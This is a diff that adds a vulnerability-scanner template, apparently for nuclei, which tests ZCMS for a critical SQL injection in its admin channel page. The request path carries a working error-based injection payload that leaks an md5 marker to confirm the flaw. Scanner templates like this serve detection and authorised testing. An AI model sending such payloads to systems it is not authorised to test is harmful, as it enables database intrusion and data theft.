@@ -1,0 +1,32 @@
+id: zcms-v3-sqli
+name: ZCMS - SQL Injection
+author: princechaddha
+severity: critical
+description: ZCMS contains a SQL injection vulnerability. An attacker can possibly obtain sensitive information from a database, modify data, and execute unauthorized administrative operations in the context of the affected site.
+tags:
+- zcms
+- sqli
+- vuln
+- nuclei
+references:
+- https://www.anquanke.com/post/id/183241
+info:
+  cwe-id: CWE-89
+  cvss-score: 10
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H
+  imported-from: nuclei
+variables:
+  num: '999999999'
+requests:
+- method: GET
+  path:
+  - /admin/cms_channel.php?del=123456+AND+(SELECT+1+FROM(SELECT+COUNT(*)%2cCONCAT(0x7e%2cmd5(999999999)%2c0x7e%2cFLOOR(RAND(0)*2))x+FROM+INFORMATION_SCHEMA.CHARACTER_SETS+GROUP+BY+x)a)--%2b'
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - c8c605999f3d8352d7bb792cf3fdb25b
+  - type: status
+    status:
+    - 200
